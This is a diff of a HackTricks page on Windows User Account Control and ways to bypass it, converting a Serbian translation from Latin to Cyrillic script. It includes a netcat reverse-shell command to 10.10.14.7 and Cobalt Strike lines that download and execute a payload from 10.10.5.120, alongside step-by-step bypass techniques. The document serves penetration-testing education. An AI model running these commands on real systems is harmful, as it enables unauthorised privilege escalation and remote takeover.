@@ -1,61 +1,61 @@
-# UAC - Kontrola korisničkog naloga
+# <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC - Контрола корисничког налога
 
 {{#include ../../banners/hacktricks-training.md}}
 
 ## UAC
 
-[Kontrola korisničkog naloga (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) je funkcija koja omogućava **upit za potvrdu pri aktivnostima sa povišenim privilegijama**. Aplikacije imaju različite nivoe `integrity`, a program sa **visokim nivoom** može da obavlja zadatke koji **potencijalno mogu da ugroze sistem**. Kada je UAC omogućen, aplikacije i zadaci se uvek **pokreću u bezbednosnom kontekstu naloga koji nije administratorski**, osim ako administrator izričito ne odobri tim aplikacijama/zadacima pristup sistemu na administratorskom nivou. To je funkcija pogodnosti koja štiti administratore od nenamernih izmena, ali se ne smatra bezbednosnom granicom.<sup>[[2]](#references)</sup>
+[Контрола корисничког налога (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) је функција која омогућава **упит за потврду радњи са повишеним привилегијама**. Апликације имају различите нивое `integrity`, а програм са **високим нивоом** може да обавља задатке који **могу потенцијално да угрозе систем**. Када је UAC омогућен, апликације и задаци се увек **извршавају у безбедносном контексту налога који није администраторски** , осим ако администратор изричито не одобри тим апликацијама/задацима приступ систему на нивоу администратора ради извршавања. То је функција погодности која штити администраторе од ненамерних промена, али се не сматра безбедносном границом.<sup>[[2]](#references)</sup>
 
-Više informacija o nivoima integriteta:
+За више информација о нивоима интегритета:
 
 
 {{#ref}}
 ../windows-local-privilege-escalation/integrity-levels.md
 {{#endref}}
 
-Kada je UAC aktivan, administratorski korisnik dobija 2 tokena: standardni korisnički token za uobičajene radnje na srednjem nivou integriteta i token sa administratorskim privilegijama.
+Када је UAC активан, корисник администратор добија два токена: стандардни кориснички токен за уобичајене радње на средњем нивоу интегритета и токен са администраторским привилегијама.
 
-Ova [stranica](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) detaljno objašnjava kako UAC funkcioniše, uključujući proces prijavljivanja, korisničko iskustvo i arhitekturu UAC-a.<sup>[[2]](#references)</sup> Administratori mogu da koriste bezbednosne smernice za podešavanje načina rada UAC-a u svojoj organizaciji, lokalno (pomoću secpol.msc) ili tako što će ih konfigurisati i primeniti putem Group Policy Objects (GPO) u Active Directory domenskom okruženju. Različita podešavanja detaljno su objašnjena [ovde](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings). Za UAC se može podesiti 10 postavki Group Policy. Sledeća tabela pruža dodatne detalje:
+Ова [страница](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) детаљно описује рад UAC-а и обухвата процес пријављивања, корисничко искуство, као и архитектуру UAC-а.<sup>[[2]](#references)</sup> Администратори могу да користе безбедносне смернице за конфигурисање рада UAC-а у складу са потребама своје организације на локалном нивоу (помоћу програма secpol.msc), или да их конфигуришу и дистрибуирају путем објеката смерница групе (GPO) у окружењу домена Active Directory. Различита подешавања су детаљно описана [овде](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings). За UAC се може подесити 10 поставки смерница групе. Следећа табела садржи додатне детаље:
 
-| Postavka Group Policy                                                                                                                                                                                                                                                                                                                                                           | Ključ registratora                | Podrazumevana postavka                                              |
+| Поставка смерница групе                                                                                                                                                                                                                                                                                                                                                           | Кључ регистратора                | Подразумевана поставка                                              |
 | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ | --------------------------- | ------------------------------------------------------------ |
-| [Kontrola korisničkog naloga: Režim odobravanja administratora za ugrađeni administratorski nalog](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-admin-approval-mode-for-the-built-in-administrator-account)                                                                                                           | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\FilterAdministratorToken`   | `0` (Onemogućeno)                                             |
-| [Kontrola korisničkog naloga: Ponašanje upita za podizanje privilegija za administratore u režimu odobravanja administratora](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-administrators-in-admin-approval-mode)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin` | `5` (Traži potvrdu za binarne datoteke koje nisu Windows, na bezbednoj radnoj površini) |
-| [Kontrola korisničkog naloga: Ponašanje upita za podizanje privilegija za standardne korisnike](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-standard-users)                                                                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorUser`  | `1` (Traži akreditive na bezbednoj radnoj površini)         |
-| [Kontrola korisničkog naloga: Otkrivanje instalacija aplikacija i traženje podizanja privilegija](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-detect-application-installations-and-prompt-for-elevation)                                                                                                 | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableInstallerDetection`   | `1` (Omogućeno; podrazumevano onemogućeno u izdanju Enterprise)           |
-| [Kontrola korisničkog naloga: Podizanje privilegija samo za potpisane i proverene izvršne datoteke](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-executables-that-are-signed-and-validated)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ValidateAdminCodeSignatures` | `0` (Onemogućeno)                                             |
-| [Kontrola korisničkog naloga: Podizanje privilegija samo za UIAccess aplikacije instalirane na bezbednim lokacijama](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-uiaccess-applications-that-are-installed-in-secure-locations)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableSecureUIAPaths`       | `1` (Omogućeno)                                              |
-| [Kontrola korisničkog naloga: Pokretanje svih administratora u režimu odobravanja administratora](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-run-all-administrators-in-admin-approval-mode)                                                                                                                            | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableLUA`                  | `1` (Omogućeno)                                              |
-| [Kontrola korisničkog naloga: Omogućavanje UIAccess aplikacijama da traže podizanje privilegija bez korišćenja bezbedne radne površine](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-allow-uiaccess-applications-to-prompt-for-elevation-without-using-the-secure-desktop)                                   | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableUIADesktopToggle`     | `0` (Onemogućeno)                                             |
-| [Kontrola korisničkog naloga: Prebacivanje na bezbednu radnu površinu prilikom upita za podizanje privilegija](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-switch-to-the-secure-desktop-when-prompting-for-elevation)                                                                               | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\PromptOnSecureDesktop`      | `1` (Omogućeno)                                              |
-| [Kontrola korisničkog naloga: Virtuelizacija neuspelih upisa datoteka i registratora na lokacije za pojedinačne korisnike](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-virtualize-file-and-registry-write-failures-to-per-user-locations)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableVirtualization`       | `1` (Omogućeno)                                              |
+| [Контрола корисничког налога: Режим одобравања администратора за уграђени администраторски налог](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-admin-approval-mode-for-the-built-in-administrator-account)                                                                                                           | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\FilterAdministratorToken`   | `0` (Онемогућено)                                             |
+| [Контрола корисничког налога: Понашање упита за повишење привилегија за администраторе у режиму одобравања администратора](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-administrators-in-admin-approval-mode)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorAdmin` | `5` (Тражи сагласност за бинарне датотеке које нису из оперативног система Windows на безбедној радној површини) |
+| [Контрола корисничког налога: Понашање упита за повишење привилегија за стандардне кориснике](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-behavior-of-the-elevation-prompt-for-standard-users)                                                                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ConsentPromptBehaviorUser`  | `1` (Тражи акредитиве на безбедној радној површини)         |
+| [Контрола корисничког налога: Откривање инсталација апликација и упит за повишење привилегија](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-detect-application-installations-and-prompt-for-elevation)                                                                                                 | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableInstallerDetection`   | `1` (Омогућено; подразумевано онемогућено у издању Enterprise)           |
+| [Контрола корисничког налога: Повисуј привилегије само извршним датотекама које су потписане и проверене](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-executables-that-are-signed-and-validated)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\ValidateAdminCodeSignatures` | `0` (Онемогућено)                                             |
+| [Контрола корисничког налога: Повисуј привилегије само апликацијама UIAccess које су инсталиране на безбедним локацијама](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-only-elevate-uiaccess-applications-that-are-installed-in-secure-locations)                                                             | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableSecureUIAPaths`       | `1` (Омогућено)                                              |
+| [Контрола корисничког налога: Покрени све администраторе у режиму одобравања администратора](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-run-all-administrators-in-admin-approval-mode)                                                                                                                            | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableLUA`                  | `1` (Омогућено)                                              |
+| [Контрола корисничког налога: Дозволи апликацијама UIAccess да затраже повишене привилегије без коришћења безбедне радне површине](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-allow-uiaccess-applications-to-prompt-for-elevation-without-using-the-secure-desktop)                                   | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableUIADesktopToggle`     | `0` (Онемогућено)                                             |
+| [Контрола корисничког налога: Пређи на безбедну радну површину приликом захтева за повишене привилегије](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-switch-to-the-secure-desktop-when-prompting-for-elevation)                                                                               | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\PromptOnSecureDesktop`      | `1` (Омогућено)                                              |
+| [Контрола корисничког налога: Виртуелизуј неуспела уписивања у датотеке и регистар на локације појединачних корисника](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/user-account-control-security-policy-settings#user-account-control-virtualize-file-and-registry-write-failures-to-per-user-locations)                                                                     | `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System\EnableVirtualization`       | `1` (Омогућено)                                              |
 
-### Smernice za instaliranje softvera u Windows-u
+### <span class="translation-source-anchor" id="policies-for-installing-software-on-windows"></span>Смернице за инсталирање софтвера у оперативном систему Windows
 
-**Lokalne bezbednosne smernice** (u većini sistema „secpol.msc“) podrazumevano su konfigurisane tako da **sprečavaju korisnike koji nisu administratori da instaliraju softver**. To znači da čak i ako korisnik koji nije administrator može da preuzme instalacioni program za vaš softver, neće moći da ga pokrene bez administratorskog naloga.
+**Локалне безбедносне смернице** ("secpol.msc" на већини система) подразумевано су подешене тако да **спрече кориснике који нису администратори да инсталирају софтвер**. То значи да чак и ако корисник који није администратор може да преузме инсталациони програм вашег софтвера, неће моћи да га покрене без администраторског налога.
 
-### Ključevi registratora za zahtev UAC-a za podizanje privilegija
+### <span class="translation-source-anchor" id="registry-keys-to-force-uac-to-ask-for-elevation"></span>Кључеви регистратора за принудно тражење повишених привилегија у UAC-у
 
-Kao standardni korisnik bez administratorskih prava možete podesiti da UAC **traži akreditive od „standardnog“ naloga** kada pokuša da obavi određene radnje. Za to je potrebno izmeniti određene **ključeve registratora**, za šta su vam potrebne administratorske dozvole, osim ako postoji **UAC bypass** ili je napadač već prijavljen kao administrator.
+Као стандардни корисник без администраторских права, можете обезбедити да UAC од стандардног налога **затражи акредитиве** када покуша да обави одређене радње. За ову радњу потребно је изменити одређене **кључеве регистратора**, за шта су вам потребне администраторске дозволе, осим ако не постоји **заобилажење UAC-а** или ако је нападач већ пријављен као администратор.
 
-Čak i ako je korisnik u grupi **Administrators**, ove izmene primoravaju korisnika da **ponovo unese akreditive svog naloga** kako bi obavio administrativne radnje.
+Чак и ако је корисник у групи **Администратори** , ове измене приморавају корисника да **поново унесе акредитиве налога** да би обављао административне радње.
 
-**U praksi je ovo korisno samo ako već imate token sa povišenim privilegijama, UAC bypass ili pogrešnu konfiguraciju koja vam omogućava da menjate ove ključeve; u suprotnom će sam upis u registrator biti blokiran.**
+**У пракси је ово корисно само ако већ имате токен са повишеним привилегијама, заобилажење UAC-а или погрешну конфигурацију која вам омогућава да измените ове кључеве; у супротном, упис у регистар је блокиран.**
 
-Ključevi i unosi registratora koje treba izmeniti su sledeći (podrazumevane vrednosti su navedene u zagradama):
+Кључеви и уноси регистратора које морате да измените су следећи (са подразумеваним вредностима у заградама):
 
 - `HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System`:
   - `ConsentPromptBehaviorUser` = 1 (3)
   - `ConsentPromptBehaviorAdmin` = 1 (5)
   - `PromptOnSecureDesktop` = 1 (1)
 
-Ovo se može uraditi i ručno pomoću alata Local Security Policy. Nakon izmene, administrativne operacije traže od korisnika da ponovo unese svoje akreditive.
+Ово се може урадити и ручно помоћу алатке „Локалне безбедносне смернице“. Након измене, за административне операције од корисника се тражи да поново унесе своје акредитиве.
 
-### Napomena
+### <span class="translation-source-anchor" id="note"></span>Напомена
 
-**Kontrola korisničkog naloga nije bezbednosna granica.** Zato standardni korisnici ne mogu da izađu iz svojih naloga i dobiju administratorska prava bez lokalnog exploita za eskalaciju privilegija.
+**Контрола корисничког налога није безбедносна граница.** Стога стандардни корисници не могу да изађу из својих налога и стекну администраторска права без експлоата који омогућава локално повећање привилегија.
 
-### Zatražiti od korisnika „pun pristup računaru“
+### <span class="translation-source-anchor" id="ask-for-full-computer-access-to-a-user"></span>Затражите од корисника „потпун приступ рачунару“
 
 ```powershell
 hostname | Set-Clipboard
@@ -66,36 +66,36 @@ New-PSSession -Name "Case ID: 1527846" -ComputerName hostname
 Enter-PSSession -ComputerName hostname
 ```
 
-### UAC privilegije
+### <span class="translation-source-anchor" id="uac-privileges"></span>Privilegije UAC-a
 
-- Internet Explorer Protected Mode koristi provere integriteta kako bi sprečio procese sa visokim nivoom integriteta (kao što su veb-pregledači) da pristupaju podacima sa niskim nivoom integriteta (kao što je fascikla privremenih internet datoteka). To se postiže pokretanjem pregledača sa tokenom niskog integriteta. Kada pregledač pokuša da pristupi podacima uskladištenim u zoni niskog integriteta, operativni sistem proverava nivo integriteta procesa i u skladu s tim dozvoljava pristup. Ova funkcija pomaže u sprečavanju napada udaljenim izvršavanjem koda da pristupe osetljivim podacima na sistemu.
-- Kada se korisnik prijavi u Windows, sistem kreira pristupni token koji sadrži listu privilegija korisnika. Privilegije su definisane kao kombinacija korisničkih prava i mogućnosti. Token sadrži i listu korisničkih akreditiva, koji se koriste za autentifikaciju korisnika na računaru i pristup resursima na mreži.
+- Zaštićeni režim Internet Explorera koristi provere integriteta kako bi sprečio procese visokog nivoa integriteta (kao što su veb-pregledači) da pristupaju podacima niskog nivoa integriteta (kao što je fascikla privremenih internet datoteka). To se postiže pokretanjem pregledača sa tokenom niskog nivoa integriteta. Kada pregledač pokuša da pristupi podacima sačuvanim u zoni niskog nivoa integriteta, operativni sistem proverava nivo integriteta procesa i u skladu s tim odobrava pristup. Ova funkcija pomaže u sprečavanju napada udaljenim izvršavanjem koda da pristupe osetljivim podacima na sistemu.
+- Kada se korisnik prijavi u Windows, sistem kreira token za pristup koji sadrži listu privilegija korisnika. Privilegije su definisane kao kombinacija korisničkih prava i mogućnosti. Token sadrži i listu korisničkih akreditiva, koji se koriste za autentifikaciju korisnika na računaru i za pristup resursima na mreži.
 
-### Autoadminlogon
+### <span class="translation-source-anchor" id="autoadminlogon"></span>Automatska prijava administratora
 
-Da biste konfigurisali Windows da automatski prijavi određenog korisnika pri pokretanju sistema, podesite **`AutoAdminLogon` registry key**. Ovo je korisno u okruženjima sa kioscima ili za potrebe testiranja. Koristite ovo samo na bezbednim sistemima jer se lozinka izlaže u registru.
+Da biste konfigurisali Windows tako da se određeni korisnik automatski prijavljuje pri pokretanju sistema, podesite **registracioni ključ `AutoAdminLogon`**. Ovo je korisno za kioske ili potrebe testiranja. Koristite ovu mogućnost samo na bezbednim sistemima jer lozinku izlaže u registru.
 
-Podesite sledeće ključeve pomoću Registry Editor-a ili komande `reg add`:
+Podesite sledeće ključeve pomoću uređivača registra ili komande `reg add`:
 
 - `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon`:
   - `AutoAdminLogon` = 1
-  - `DefaultUsername` = username
-  - `DefaultPassword` = password
+  - `DefaultUsername` = korisničko ime
+  - `DefaultPassword` = lozinka
 
-Da biste se vratili na uobičajeno ponašanje pri prijavljivanju, podesite `AutoAdminLogon` na 0.
+Da biste se vratili na uobičajeni način prijavljivanja, podesite `AutoAdminLogon` na 0.
 
-## UAC bypass
+## <span class="translation-source-anchor" id="uac-bypass"></span>Zaobilaženje UAC-a
 
 > [!TIP]
-> Imajte na umu da je UAC bypass jednostavan ako imate grafički pristup žrtvi, jer možete jednostavno da kliknete na „Yes“ kada se pojavi UAC prompt.
+> Imajte na umu da je zaobilaženje UAC-a jednostavno ako imate grafički pristup žrtvinom računaru, jer možete samo da kliknete na „Yes“ kada se pojavi UAC upit.
 
-UAC bypass je potreban u sledećoj situaciji: **UAC je aktiviran, vaš proces se izvršava u kontekstu srednjeg nivoa integriteta, a vaš korisnik pripada grupi administratora**.
+Zaobilaženje UAC-a je potrebno u sledećoj situaciji: **UAC je aktiviran, vaš proces se izvršava u kontekstu srednjeg nivoa integriteta, a vaš korisnik pripada grupi administratora**.
 
-Važno je napomenuti da je **mnogo teže zaobići UAC ako je podešen na najviši nivo bezbednosti (Always) nego ako je podešen na neki od ostalih nivoa (Default).**
+Važno je napomenuti da je **mnogo teže zaobići UAC kada je podešen na najviši nivo bezbednosti (Always) nego na bilo koji drugi nivo (Default).**
 
-### Brza provera iz ljuske sa srednjim nivoom integriteta
+### <span class="translation-source-anchor" id="fast-triage-from-a-medium-integrity-shell"></span>Brza početna procena iz ljuske srednjeg nivoa integriteta
 
-Pre nego što pokušate bypass, potvrdite da ste u odgovarajućoj situaciji i utvrdite verziju sistema kako biste pronašli poznate metode koje rade:
+Pre nego što pokušate da zaobiđete zaštitu, potvrdite da ste u odgovarajućoj situaciji i uporedite verziju sistema domaćina sa poznatim funkcionalnim metodama:
 
 ```powershell
 whoami /groups
@@ -107,13 +107,13 @@ schtasks /Query /TN "\Microsoft\Windows\DiskCleanup\SilentCleanup"
 ```
 
 Praktične napomene:
-- Ako je `EnableLUA=0`, nije vam potreban bypass: svaki admin token može direktno da zatraži high integrity.
-- `ConsentPromptBehaviorAdmin=2` ili `5` je uobičajen scenario za auto-elevate / COM-based bypasses.
-- `Always Notify` podiže lestvicu, ali ipak testirajte konkretnu verziju umesto da pretpostavite da bypass neće uspeti: UACME i dalje prati neke metode kompatibilne sa `AlwaysNotify` na novijim verzijama Windowsa.<sup>[[3]](#references)</sup>
+- Ako je `EnableLUA=0`, zaobilaženje nije potrebno: svaki administratorski token može direktno da zatraži visok nivo integriteta.
+- `ConsentPromptBehaviorAdmin=2` ili `5` uobičajen je scenario za metode automatskog podizanja privilegija ili zaobilaženja zasnovane na COM-u.
+- `Always Notify` postavlja viši prag, ali ipak treba testirati konkretnu verziju umesto da pretpostavite da metod neće uspeti: UACME i dalje prati neke metode `AlwaysNotify compatible` na novijim verzijama Windowsa.<sup>[[3]](#references)</sup>
 
-### UAC onemogućen
+### <span class="translation-source-anchor" id="uac-disabled"></span>UAC је онемогућен
 
-Ako je UAC već onemogućen (`ConsentPromptBehaviorAdmin` je **`0`**), možete da **pokrenete reverse shell sa admin privilegijama** (high integrity level) koristeći nešto poput:
+Ако је UAC већ онемогућен (`ConsentPromptBehaviorAdmin` је **`0`**), можете **покренути обрнуту љуску са администраторским привилегијама** (висок ниво интегритета) помоћу нечег попут:
 
 ```bash
 #Put your reverse shell instead of "calc.exe"
@@ -121,31 +121,31 @@ Start-Process powershell -Verb runAs "calc.exe"
 Start-Process powershell -Verb runAs "C:\Windows\Temp\nc.exe -e powershell 10.10.14.7 4444"
 ```
 
-#### UAC bypass pomoću dupliranja tokena
+#### <span class="translation-source-anchor" id="uac-bypass-with-token-duplication"></span>Заобилажење UAC-а дуплирањем токена
 
 - [https://ijustwannared.team/2017/11/05/uac-bypass-with-token-duplication/](https://ijustwannared.team/2017/11/05/uac-bypass-with-token-duplication/)
 - [https://www.tiraniddo.dev/2018/10/farewell-to-token-stealing-uac-bypass.html](https://www.tiraniddo.dev/2018/10/farewell-to-token-stealing-uac-bypass.html)
 
-### Lokalni RPC + ponovo upotrebljiv debug objekat
+### <span class="translation-source-anchor" id="local-rpc--reusable-debug-object"></span>Локални RPC + поново употребљиви објекат за отклањање грешака
 
-Lokalni RPC interfejs AppInfo `201ef99a-7fa0-444c-9399-19ba84f12a1a` može da kreira proces sa omogućenim debuggingom. Procesi kreirani uz debugging na istoj niti dele debug objekat te niti; događaj kreiranja sadrži handle procesa sa punim pristupom, čak i kada sam RPC rezultat daje samo ograničen pristup. Time ponovna upotreba debug objekta postaje UAC primitiva za člana grupe Administrators sa srednjim nivoom integriteta.<sup>[[11]](#references)[[12]](#references)</sup>
+Локални RPC интерфејс AppInfo `201ef99a-7fa0-444c-9399-19ba84f12a1a` може да креира процес са омогућеним отклањањем грешака. Процеси креирани ради отклањања грешака на истој нити деле њен објекат за отклањање грешака; догађај отклањања грешке при креирању садржи ручицу процеса са пуним приступом, чак и када резултат RPC позива сам по себи одобрава само ограничен приступ. То претвара поновну употребу објекта за отклањање грешака у механизам за заобилажење UAC-а за члана групе Administrators са средњим нивоом интегритета.<sup>[[11]](#references)[[12]](#references)</sup>
 
-Praktičan niz koraka je:<sup>[[11]](#references)[[12]](#references)</sup>
+Практичан низ корака је:<sup>[[11]](#references)[[12]](#references)</sup>
 
-1. Pozovite lokalnu RPC metodu (direktno ili preko `NdrAsyncClientCall`) da biste kreirali ne-elevated pomoćni proces sa omogućenim debuggingom.
-2. Upitom preko `NtQueryInformationProcess` pribavite `ProcessDebugObjectHandle`, odvojite ga pomoću `NtRemoveProcessDebug`, zadržite objekat i prekinite pomoćni proces.
-3. Pomoću istog RPC interfejsa kreirajte pouzdan auto-elevated proces, a zatim povežite sačuvani objekat sa pozivajućom niti preko `DbgUiSetThreadDebugObject`.
-4. Pozovite `WaitForDebugEvent` i preuzmite handle procesa iz `CREATE_PROCESS_DEBUG_EVENT`; duplirajte ga pomoću `NtDuplicateObject` pre nastavka.
-5. Prosledite duplirani handle funkciji `UpdateProcThreadAttribute(PROC_THREAD_ATTRIBUTE_PARENT_PROCESS, ...)` i pokrenite payload pomoću proširene strukture startup-info. Time se ponovo koristi kontekst elevated procesa, a detetu se dodeljuje roditeljski odnos koji izgleda pouzdano.
+1. Позовите локални RPC метод (директно или преко `NdrAsyncClientCall`) да бисте креирали жртвени процес који није повишен, са омогућеним отклањањем грешака.
+2. Упитајте `ProcessDebugObjectHandle` помоћу `NtQueryInformationProcess`, одвојте га помоћу `NtRemoveProcessDebug`, задржите објекат и прекините жртвени процес.
+3. Користите исти RPC интерфејс да креирате поуздани процес који се аутоматски повишава, а затим повежите сачувани објекат са позивајућом нити помоћу `DbgUiSetThreadDebugObject`.
+4. Позовите `WaitForDebugEvent` и преузмите ручицу процеса из догађаја `CREATE_PROCESS_DEBUG_EVENT`; дуплирајте је помоћу `NtDuplicateObject` пре него што наставите.
+5. Проследите дуплирану ручицу функцији `UpdateProcThreadAttribute(PROC_THREAD_ATTRIBUTE_PARENT_PROCESS, ...)` и покрените корисни терет помоћу проширене структуре почетних информација. Тиме се поново користи контекст повишеног процеса, а подређеном процесу се додељује веза са родитељем која изгледа поуздано.
 
-Potražite ovaj kratak niz radnji, a ne samo auto-elevated binarnu datoteku: kreiranje procesa preko lokalnog AppInfo RPC-a, upite za `ProcessDebugObjectHandle`, odvajanje i ponovno povezivanje debuggera, neposredni događaj kreiranja procesa za debugging, dupliranje handle-a i dete čiji zabeleženi roditeljski proces nije proces koji je pozvao API-je za kreiranje.<sup>[[12]](#references)</sup>
+Тражите кратак низ догађаја, а не само бинарну датотеку која се аутоматски повишава: креирање процеса преко локалног RPC-а AppInfo, упити за `ProcessDebugObjectHandle`, одвајање и поновно повезивање отклањача грешака, непосредан догађај отклањања грешке при креирању, дуплирање ручице, и подређени процес чији забележени родитељ не одговара процесу који је обавио API позиве за креирање.<sup>[[12]](#references)</sup>
 
-### **Veoma** osnovni UAC „bypass“ (pun pristup sistemu datoteka)
+### <span class="translation-source-anchor" id="very-basic-uac-bypass-full-file-system-access"></span>**Веома** основно „заобилажење“ UAC-а (пун приступ систему датотека)
 
-Ako imate shell sa korisnikom koji pripada grupi Administrators, možete da **montirate C$** SMB deljeni resurs (sistem datoteka) lokalno kao novi disk i imaćete **pristup svemu unutar sistema datoteka** (čak i početnoj fascikli Administratora).
+Ако имате љуску корисника који је члан групе Administrators, можете **монтирати дељени ресурс C$** преко SMB-а (систем датотека) локално као нови диск и имаћете **приступ свему у систему датотека** (чак и почетној фасцикли администратора).
 
 > [!WARNING]
-> **Izgleda da ovaj trik više ne funkcioniše**
+> **Изгледа да овај трик више не функционише**
 
 ```bash
 net use Z: \\127.0.0.1\c$
@@ -155,9 +155,9 @@ cd C$
 dir \\127.0.0.1\c$\Users\Administrator\Desktop
 ```
 
-### Zaobilaženje UAC-a pomoću Cobalt Strike-a
+### <span class="translation-source-anchor" id="uac-bypass-with-cobalt-strike"></span>Заобилажење UAC-а помоћу Cobalt Strike-а
 
-Tehnike za Cobalt Strike će raditi samo ako UAC nije podešen na maksimalni nivo bezbednosti.
+Технике за Cobalt Strike функционишу само ако UAC није подешен на највиши безбедносни ниво
 
 ```bash
 # UAC bypass via token duplication
@@ -171,27 +171,27 @@ runasadmin uac-token-duplication powershell.exe -nop -w hidden -c "IEX ((new-obj
 runasadmin uac-cmstplua powershell.exe -nop -w hidden -c "IEX ((new-object net.webclient).downloadstring('http://10.10.5.120:80/b'))"
 ```
 
-**Empire** i **Metasploit** takođe imaju nekoliko modula za **bypass** **UAC-a**.
+**Empire** и **Metasploit** такође имају неколико модула за **заобилажење** **UAC-а**.
 
-### Elevirani COM interfejsi (`ICMLuaUtil` / `CMSTPLUA`)
+### <span class="translation-source-anchor" id="elevated-com-interfaces-icmluautil--cmstplua"></span>Повишени COM интерфејси (`ICMLuaUtil` / `CMSTPLUA`)
 
-Auto-elevirani COM objekti i dalje predstavljaju praktičnu UAC površinu na modernim verzijama sistema. UACME i dalje prati `ICMLuaUtil` kao funkcionalan na aktuelnim verzijama Windowsa, a ofanzivni alati nastavljaju da prilagođavaju `CMSTPLUA` kombinovanjem procesa na interaktivnoj radnoj površini, 64-bitnog izvršavanja i ponekad lažnog predstavljanja PEB-a/procesa pre pozivanja COM Elevation Moniker-a.<sup>[[3]](#references)</sup>
+COM објекти који се аутоматски повишавају и даље представљају практичну површину за напад на UAC у савременим верзијама. UACME и даље бележи `ICMLuaUtil` као функционалан у актуелним гранама Windows-а, а алати за офанзивну безбедност настављају да прилагођавају `CMSTPLUA` комбиновањем интерактивног процеса радне површине, 64-битног извршавања и понекад маскирања PEB-а/процеса пре позивања COM Elevation Moniker-а.<sup>[[3]](#references)</sup>
 
 Praktični saveti:
-- Dajte prednost **64-bitnom** procesu u korisnikovoj **interaktivnoj sesiji** (najčešće `explorer.exe` ili njegovom podređenom procesu).
-- Ako raw shell ne uspe, pokušajte ponovo iz BOF / UACME implementacije umesto korišćenja naivnog `CreateProcess` omotača.
-- Očekujte da se podređeni proces pokrene kao **zaseban elevirani proces**; mnogi BOF-ovi ne eleviraju trenutni beacon direktno.
